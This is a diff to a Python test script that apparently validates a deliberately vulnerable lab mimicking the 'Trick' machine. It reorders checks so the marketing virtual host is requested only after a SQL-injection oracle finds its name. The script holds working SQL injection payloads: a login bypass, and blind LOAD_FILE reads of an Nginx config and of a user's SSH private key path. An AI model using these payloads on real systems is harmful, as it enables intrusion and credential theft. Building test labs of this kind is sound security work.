@@ -97,11 +97,9 @@ def main():
     print("== Virtual-host discovery ==")
     landing = http("trick.test", "/")
     payroll = http("preprod-payroll.trick.test", "/")
-    marketing = http("preprod-marketing.trick.test", "/")
     assert "Coming Soon" in landing
     assert "Payroll Management System" in payroll
-    assert "Technology that moves your business forward" in marketing
-    print("PASS: default, payroll and marketing virtual hosts are distinct")
+    print("PASS: default and AXFR-discovered payroll virtual hosts are distinct")
 
     # Ordinary authenticated workflows must operate on actual MariaDB records,
     # not just a fake admin dashboard reachable after a vulnerable login.
@@ -139,6 +137,11 @@ def main():
     assert login_probe("' OR 1=1 -- -") == "1"
     marker = "' OR IF(LOCATE('preprod-marketing.trick.test',LOAD_FILE('/etc/nginx/http.d/trick.conf'))>0,1,0)=1 -- -"
     assert login_probe(marker) == "1", "MariaDB FILE read did not expose the actual Nginx vhost config"
+    # Only request the Marketing vhost after the SQLi/FILE oracle has confirmed
+    # that its hostname is present in the actual Nginx configuration.
+    marketing = http("preprod-marketing.trick.test", "/")
+    assert "Technology that moves your business forward" in marketing
+    print("PASS: SQLi/FILE discovery reveals the Marketing virtual host before it is accessed")
     negative = "' OR IF(LOCATE('not-a-vhost.invalid',LOAD_FILE('/etc/nginx/http.d/trick.conf'))>0,1,0)=1 -- -"
     assert login_probe(negative) == "3", "boolean false condition did not change the response"
     denied_key = "' OR IF(LOAD_FILE('/home/michael/.ssh/id_rsa') IS NULL,1,0)=1 -- -"
